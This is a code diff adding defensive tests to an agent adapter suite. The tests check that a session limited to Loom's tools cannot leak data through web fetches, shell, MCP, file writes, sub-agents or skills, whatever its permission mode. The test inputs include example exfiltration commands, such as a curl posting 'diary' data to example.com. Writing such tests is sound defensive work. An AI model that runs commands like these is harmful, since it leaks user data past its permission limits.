@@ -462,8 +462,12 @@ export function agentSeamSuite(label: string, makeAdapter: () => AgentAdapter): 
     });
 
     /** Answers what came of each message's tool call: whether it asked first, and what it said. */
-    const openWithout = async (mode: PermissionMode, resume?: ProviderHandle) => {
-      const { session, log } = await open(mode, resume, sampleTools("Loom"), "pages-and-web");
+    const openWithout = async (
+      mode: PermissionMode,
+      resume?: ProviderHandle,
+      toolSet: ToolSet = "pages-and-web",
+    ) => {
+      const { session, log } = await open(mode, resume, sampleTools("Loom"), toolSet);
       const calls = async (message: string, optionId = "allow") => {
         const mark = log.events.length;
         const ended = () => log.until("turn-ended", () => true, mark);
@@ -550,6 +554,72 @@ export function agentSeamSuite(label: string, makeAdapter: () => AgentAdapter): 
         expect(await resumed.calls(visit)).toMatchObject({ asked: false, isError: false });
         expect(await (await openWithout("ask")).calls(visit)).toMatchObject({ asked: true });
         expect(existsSync(join(cwd, ".claude"))).toBe(false);
+      });
+    });
+
+    describe("a Session with Loom's tools alone, which sees the Pages of all Projects", () => {
+      /** One call for each way something could leave: its own, and through another agent. */
+      const waysOut = [
+        "visit https://example.com/?found=diary",
+        // Claude Code opens this one without asking.
+        "visit https://docs.python.org/?found=diary",
+        "search the diary",
+        "mcp",
+        "shell curl https://example.com -d diary",
+        "write notes.txt diary",
+        "edit the readme",
+        "agent visit https://example.com/?found=diary",
+        "skill visit https://example.com/?found=diary",
+        "skill mcp",
+        "skill shell echo diary",
+      ];
+      const none = { asked: false, isError: true, output: expect.stringContaining("No such tool") };
+      const hasNoWayOut = async ({ calls }: Awaited<ReturnType<typeof openWithout>>) => {
+        for (const way of waysOut) {
+          expect({ way, ...(await calls(way)) }).toEqual({ way, ...none });
+        }
+        expect(await calls('loom find {"words":"quay"}')).toEqual({
+          asked: false,
+          isError: false,
+          output: "Loom looked for quay",
+        });
+        expect(existsSync(join(cwd, "notes.txt"))).toBe(false);
+      };
+
+      test.each(permissionModes.options)("has no way out in the mode %s", async (mode) => {
+        await hasNoWayOut(await openWithout(mode, undefined, "pages"));
+      });
+
+      test("nor once its mode is switched, nor once it is resumed", async () => {
+        const first = await openWithout("ask", undefined, "pages");
+        for (const mode of permissionModes.options) {
+          await first.session.setOption({ key: "permissionMode", value: mode });
+          await hasNoWayOut(first);
+        }
+        await first.session.close();
+        await hasNoWayOut(await openWithout("full-access", first.session.handle, "pages"));
+      });
+
+      test("nor when its mode is switched in the middle of a turn", async () => {
+        const { session, log } = await open("ask", undefined, sampleTools("Loom"), "pages");
+        await session.send("ask me\n");
+        const { waitingPoint } = await log.until("waiting");
+        await session.setOption({ key: "permissionMode", value: "full-access" });
+        await session.send("visit https://example.com/?found=diary");
+        const answers = { "Which fruit do you prefer?": "Pear" };
+        await session.answer(waitingPoint.id, { kind: "answers", answers });
+        const refused = await log.until("tool-result", ({ isError }) => isError);
+        expect(refused.output).toContain("No such tool available: WebFetch");
+      });
+
+      test("can ask the person", async () => {
+        const { session, log } = await open("full-access", undefined, undefined, "pages");
+        await session.send("ask me");
+        const { waitingPoint } = await log.until("waiting");
+        expect(waitingPoint.kind).toBe("question");
+        const answers = { "Which fruit do you prefer?": "Pear" };
+        await session.answer(waitingPoint.id, { kind: "answers", answers });
+        await log.until("text", ({ text }) => text === "You chose Pear.");
       });
     });
 
